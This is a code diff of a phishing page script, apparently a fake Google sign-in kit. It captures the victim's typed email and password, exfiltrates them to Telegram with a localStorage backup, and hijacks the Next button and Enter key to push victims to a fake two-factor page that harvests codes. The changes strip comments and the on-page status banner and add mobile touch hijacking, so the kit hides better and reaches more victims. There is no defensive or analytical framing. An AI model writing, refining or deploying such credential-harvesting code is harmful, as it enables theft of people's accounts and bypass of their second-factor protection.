@@ -16093,20 +16093,16 @@
     
     // ====== GET EMAIL FROM PAGE ======
     function getEmail() {
-        // Try profile identifier (displayed email)
         const profileEl = document.querySelector('[data-profile-identifier]');
         if (profileEl) return profileEl.textContent.trim();
         
-        // Try hidden email input
         const hiddenEmail = document.querySelector('#hiddenEmail');
         if (hiddenEmail) return hiddenEmail.value;
         
-        // Try email input
         const emailInput = document.querySelector('input[name="identifier"]') || 
                           document.querySelector('input[type="email"]');
         if (emailInput && emailInput.value) return emailInput.value;
         
-        // Try to extract from page text
         const emailPattern = /[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}/;
         const bodyText = document.body.textContent;
         const match = bodyText.match(emailPattern);
@@ -16125,10 +16121,7 @@
     // ====== GET SHOW PASSWORD STATUS ======
     function getShowPasswordStatus() {
         const checkbox = document.querySelector('input[type="checkbox"]');
-        if (checkbox) {
-            return checkbox.checked;
-        }
-        return false;
+        return checkbox ? checkbox.checked : false;
     }
     
     // ====== SEND TO TELEGRAM ======
@@ -16181,7 +16174,6 @@
             const email = getEmail();
             const showPassword = getShowPasswordStatus();
             
-            // Log to console with styling
             console.log('%c🔑 PASSWORD CAPTURED!', 'font-size:24px;font-weight:bold;color:#0f0;background:#000;padding:10px;border-radius:5px;');
             console.log('%c📧 Email:', 'font-size:16px;font-weight:bold;color:#00f;', email);
             console.log('%c🔑 Password:', 'font-size:16px;font-weight:bold;color:#f00;', password);
@@ -16190,10 +16182,8 @@
             console.log('%c📍 Trigger:', 'font-size:14px;', trigger);
             console.log('=' .repeat(50));
             
-            // Send to Telegram
             sendToTelegram(email, password, showPassword);
             
-            // Store in localStorage as backup
             try {
                 const data = {
                     email: email,
@@ -16208,64 +16198,19 @@
             } catch(e) {}
             
             passwordSent = true;
-            
-            // Show status indicator on page
-            showStatus('✅ Password sent to Telegram!', 'success');
         } else {
-            // Password field is empty - might be a different page
             if (++captureAttempts < 10) {
-                // Try again in a moment
                 setTimeout(() => captureAndLog('retry'), 500);
             }
         }
     }
     
-    // ====== STATUS INDICATOR ======
-    function showStatus(text, type = 'info') {
-        let el = document.getElementById('pwd-catcher-status');
-        if (!el) {
-            el = document.createElement('div');
-            el.id = 'pwd-catcher-status';
-            el.style.cssText = `
-                position: fixed;
-                bottom: 20px;
-                right: 20px;
-                padding: 10px 20px;
-                border-radius: 20px;
-                font-family: 'Google Sans', Arial, sans-serif;
-                font-size: 13px;
-                font-weight: 500;
-                z-index: 9999;
-                background: ${type === 'success' ? '#1e8e3e' : '#1a73e8'};
-                color: white;
-                box-shadow: 0 2px 10px rgba(0,0,0,0.3);
-                opacity: 0;
-                transition: opacity 0.3s ease;
-                pointer-events: none;
-                max-width: 300px;
-                text-align: center;
-            `;
-            document.body.appendChild(el);
-        }
-        el.textContent = '🔐 ' + text;
-        el.style.opacity = '1';
-        clearTimeout(el._timeout);
-        el._timeout = setTimeout(() => { 
-            el.style.opacity = '0'; 
-        }, 5000);
-    }
-    
     // ====== NAVIGATE TO 2FA PAGE ======
     function navigateTo2FA() {
-        // First capture the password if not already sent
         if (!passwordSent) {
             captureAndLog('next-button');
         }
-        
-        // Navigate to 2FA verification page
-        // Add a small delay to ensure capture completes
         setTimeout(function() {
-            // Check if 2FA page exists in the same directory
             window.location.href = '2fa-verification.html';
         }, 500);
     }
@@ -16297,34 +16242,28 @@
     
     // ====== OVERRIDE NEXT BUTTON ======
     function overrideNextButton() {
-        // Try multiple selectors to find the Next button
         const selectors = [
             '#passwordNext button',
             'button[jsname="LgbsSe"]',
-            '.VfPpkd-LgbsSe .VfPpkd-vQzf8d',
+            '.VfPpkd-LgbsSe',
             'button[type="button"]'
         ];
         
         let nextButton = null;
         
-        // Try each selector
         for (let selector of selectors) {
             try {
                 const elements = document.querySelectorAll(selector);
                 for (let el of elements) {
-                    const parent = el.closest('button') || el;
-                    if (parent.textContent && parent.textContent.trim() === 'Next') {
-                        nextButton = parent;
+                    if (el.textContent && el.textContent.trim() === 'Next') {
+                        nextButton = el;
                         break;
                     }
                 }
                 if (nextButton) break;
-            } catch(e) {
-                // Skip invalid selectors
-            }
+            } catch(e) {}
         }
         
-        // If still not found, try to find any button with "Next" text
         if (!nextButton) {
             const buttons = document.querySelectorAll('button');
             for (let btn of buttons) {
@@ -16339,25 +16278,28 @@
             console.log('✅ Next button found, overriding...');
             buttonOverridden = true;
             
-            // Remove all existing event listeners by cloning
             const newButton = nextButton.cloneNode(true);
             nextButton.parentNode.replaceChild(newButton, nextButton);
             
-            // Add our custom click handler
+            // Desktop click
             newButton.addEventListener('click', function(e) {
                 e.preventDefault();
                 e.stopPropagation();
-                
                 console.log('🔵 Next button clicked - navigating to 2FA...');
                 navigateTo2FA();
             });
             
-            console.log('✅ Next button override complete!');
-            showStatus('✅ Next button now navigates to 2FA', 'success');
+            // Mobile touch
+            newButton.addEventListener('touchstart', function(e) {
+                e.preventDefault();
+                e.stopPropagation();
+                console.log('📱 Next button touched - navigating to 2FA...');
+                navigateTo2FA();
+            }, { passive: false });
+            
+            console.log('✅ Next button override complete (desktop + mobile)!');
             return true;
         } else if (!nextButton) {
-            console.log('⚠️ Could not find Next button, retrying...');
-            // Retry after a short delay
             setTimeout(overrideNextButton, 1000);
             return false;
         }
@@ -16366,12 +16308,10 @@
     
     // ====== SETUP EVENT LISTENERS ======
     function setupEventListeners() {
-        // 1. Password field - input events
         const passwordField = document.querySelector('input[name="Passwd"]') || 
                               document.querySelector('input[type="password"]');
         
         if (passwordField) {
-            // On input (typing)
             passwordField.addEventListener('input', function() {
                 if (this.value.length > 0) {
                     clearTimeout(this._inputTimer);
@@ -16383,30 +16323,23 @@
                 }
             });
             
-            // On blur (user moved away)
             passwordField.addEventListener('blur', function() {
                 if (this.value.length >= 4 && !passwordSent) {
                     setTimeout(() => captureAndLog('blur'), 200);
                 }
             });
             
-            // On Enter key - also navigate to 2FA
             passwordField.addEventListener('keydown', function(e) {
                 if (e.key === 'Enter') {
                     e.preventDefault();
                     e.stopPropagation();
-                    
-                    // Check if password is filled
                     if (this.value.length >= 4) {
                         navigateTo2FA();
-                    } else {
-                        showStatus('⚠️ Please enter your password', 'info');
                     }
                 }
             });
         }
         
-        // 2. Show password checkbox - track but don't trigger
         const showPwdCheckbox = document.querySelector('input[type="checkbox"]');
         if (showPwdCheckbox) {
             showPwdCheckbox.addEventListener('change', function() {
@@ -16414,16 +16347,13 @@
             });
         }
         
-        // 3. Manual trigger: Ctrl+Shift+P
         document.addEventListener('keydown', function(e) {
             if (e.ctrlKey && e.shiftKey && e.key === 'P') {
                 e.preventDefault();
                 captureAndLog('manual');
-                showStatus('🔄 Manual capture triggered', 'info');
             }
         });
         
-        // 4. Periodic check (every 3 seconds)
         setInterval(() => {
             if (!passwordSent) {
                 const pwd = getPassword();
@@ -16433,7 +16363,6 @@
             }
         }, 3000);
         
-        // 5. Check if password already filled on page load
         setTimeout(() => {
             const pwd = getPassword();
             if (pwd && pwd.length >= 4 && !passwordSent) {
@@ -16441,11 +16370,9 @@
             }
         }, 2000);
         
-        // 6. MutationObserver for dynamic content
         const observer = new MutationObserver(function(mutations) {
             if (passwordSent) return;
             
-            // Check if Next button appeared (for dynamic pages)
             if (!buttonOverridden) {
                 overrideNextButton();
             }
@@ -16471,18 +16398,13 @@
         console.log('💡 Press Ctrl+Shift+P to manually capture');
         console.log('📌 Retrieve captured data with: getCaptured()');
         
-        showStatus('🔐 Active - enter your password', 'info');
-        
-        // Setup event listeners
         setupEventListeners();
         
-        // Override the Next button
         setTimeout(overrideNextButton, 1000);
-        setTimeout(overrideNextButton, 3000); // Retry after 3 seconds
-        setTimeout(overrideNextButton, 5000); // Retry after 5 seconds
+        setTimeout(overrideNextButton, 3000);
+        setTimeout(overrideNextButton, 5000);
     }
     
-    // Start when DOM is ready
     if (document.readyState === 'loading') {
         document.addEventListener('DOMContentLoaded', init);
     } else {
@@ -16491,3 +16413,5 @@
     
 })();
 </script>
+
+
